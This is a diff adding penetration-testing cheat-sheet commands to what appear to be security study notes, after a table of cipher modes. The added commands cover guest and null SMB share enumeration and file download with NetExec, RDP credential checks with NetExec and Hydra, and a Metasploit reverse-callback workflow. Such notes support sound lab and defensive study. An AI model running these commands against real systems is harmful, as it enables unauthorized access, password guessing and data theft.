@@ -191,3 +191,27 @@ Modern protocols use **Hybrid Cryptography**: **Asymmetric** (RSA, ECC, PGP — 
 | **OFB** (_Output Feedback_)       | Independent keystream generation for real-time streams. | PKCS, SSH.                                      | Cleaner stream generation than CFB.                                         |
 | **CTR** (_Counter_)               | Encrypts incrementing counter into parallel keystream.  | IPsec, BitLocker, high-speed streams.           | Fast & parallel; requires separate MAC for integrity.                       |
 | **GCM** (_Galois/Counter_)        | CTR + built-in cryptographic authentication (**AEAD**). | WiFi, VPNs, TLS 1.3.                            | **Gold Standard** — guarantees **Confidentiality + Integrity** together.    |
+
+## NetExec (`nxc`), Hydra, Metasploit & RDP
+
+```bash
+# SMB dialect, signing check, & share enumeration (Guest / NULL)
+nxc smb <TARGET_IP> -u guest -p '' --shares
+nxc smb <TARGET_IP> -u '' -p '' --shares
+
+# Authenticated SMB spider & non-interactive file download
+nxc smb <TARGET_IP> -u <USER> -p '<PASS>' --spider <SHARE> --pattern .
+nxc smb <TARGET_IP> -u <USER> -p '<PASS>' --share <SHARE> --get-file <REMOTE> <LOCAL>
+
+# Targeted credential validation on RDP (avoid high concurrency)
+nxc rdp <TARGET_IP> -u <USER> -p '<PASS>'
+hydra -l <USER> -p '<PASS>' -t 1 rdp://<TARGET_IP>
+
+# FreeRDP v3 session (Arch Linux)
+xfreerdp3 /u:<USER> /p:'<PASS>' /v:<TARGET_IP> /cert:ignore /w:1366 /h:768
+
+# Metasploit quick workflow & callback verification
+msfconsole -q
+# inside msf6: search <service> -> info <id> -> use <id> -> options -> set RHOSTS / LHOST tun0 -> set WfsDelay 20 -> run
+sudo tcpdump -i tun0 -n port 4444
+
